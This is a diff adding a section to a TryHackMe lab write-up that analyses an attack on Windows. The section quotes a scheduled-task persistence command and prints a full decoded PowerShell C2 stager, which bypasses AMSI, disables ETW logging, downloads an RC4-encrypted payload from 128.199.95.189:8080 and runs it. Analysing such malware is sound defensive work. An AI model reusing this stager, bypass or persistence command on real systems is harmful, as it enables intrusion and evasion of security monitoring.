@@ -56,3 +56,28 @@ Going back to the attack, we can guess that the attacker likely tried to create 
 
 > schtasks /Create /F /SC DAILY /ST 09:00 /TN Updater /TR 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NonI -W hidden -c \"IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKCU:\Software\Microsoft\Windows\CurrentVersion debug).debug)))\"'
 
+If we look closer we can see that before the **schtasks** command there is a large chunk of base64 text, and within the command we can clearly see the task is trying to decode from base64 and run it. I tried to decode the base64 code that is visible, but it turns out it's only a piece of the code. If we look at the Powershell command again we can see a base64 string is stored inside **HKCU:\Software\Microsoft\Windows\CurrentVersion\debug**. This likely indicates that the base64 we have right now also needs to be combined with the base64 stored away. 
+
+To start I did a strings search for **CurrentVersion** and sifted through the text:
+
+![img.png](images/currentversioncommand.png)
+
+While sifting through the text I was able to find this:
+
+![img_1.png](images/base64_chunks.png)
+
+In the first line we see the same path from earlier and following that it also has more base64.
+
+I took both of the base64 blocks and put them through CyberChef and I got this result:
+
+![img.png](images/cyberchef_output.png)
+
+Here is it in text format if you're interested:
+
+>If(\$PSVersionTable.PSVersion.Major -ge 3){\$Ref=\[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');\$Ref.GetField('amsiInitFailed','NonPublic,Static').Setvalue(\$Null,\$true);\[System.Diagnostics.Eventing.EventProvider].GetField('m_enabled','NonPublic,Instance').SetValue(\[Ref].Assembly.GetType('System.Management.Automation.Tracing.PSEtwLogProvider').GetField('etwProvider','NonPublic,Static').GetValue(\$null),0);};\[System.Net.ServicePointManager]::Expect100Continue=0;\$wc=New-Object System.Net.WebClient;\$u='Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko';\$ser=\$(\[Text.Encoding]::Unicode.GetString(\[Convert]::FromBase64String('aAB0AHQAcAA6AC8ALwAxADIAOAAuADEAOQA5AC4AOQA1AC4AMQA4ADkAOgA4ADAAOAAwAA==')));\$t='/news.php';\$wc.Headers.Add('User-Agent',\$u);\$wc.Proxy=\[System.Net.WebRequest]::DefaultWebProxy;\$wc.Proxy.Credentials = \[System.Net.CredentialCache]::DefaultNetworkCredentials;\$Script:Proxy = \$wc.Proxy;\$K=\[System.Text.Encoding]::ASCII.GetBytes('xF}DlXKtjZ9/zaS2>smYiUC+;-yLqQOp');\$R={\$D,\$K=\$Args;\$S=0..255;0..255|%{\$J=(\$J+\$S\[\$\_]+\$K\[\$\_%\$K.Count])%256;\$S\[\$\_],\$S\[\$J]=\$S\[\$J],\$S\[\$\_]};\$D|%{\$I=(\$I+1)%256;\$H=(\$H+\$S\[\$I])%256;\$S\[\$I],\$S\[\$H]=\$S\[\$H],\$S\[\$I];\$_-bxor\$S\[(\$S\[\$I]+\$S\[\$H])%256]}};\$wc.Headers.Add("Cookie","hlFKsAOj=YbML71kRmKeA503M8Vjs8W8W4fY=");\$data=\$wc.DownloadData(\$ser+\$t);\$iv=\$data\[0..3];\$data=\$data\[4..\$data.length];-join[Char[]](& \$R \$data (\$IV+$K))|IEX
+
+We also have some base64 which when translated gives us the IP address we found earlier: **http\://128.199.95.189:8080**
+
+Doing a Google search of this string reveals this is a Powershell C2 stager, it downloads an encrypted payload from a remote server, decrypts it, and then executes. If you are interested in this you can find it [here](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell).
+
+And that's the end of the room! In the TryHackMe lab the last part was completely unecessary for the room, but i decided to look further into it because I thought it was interesting.
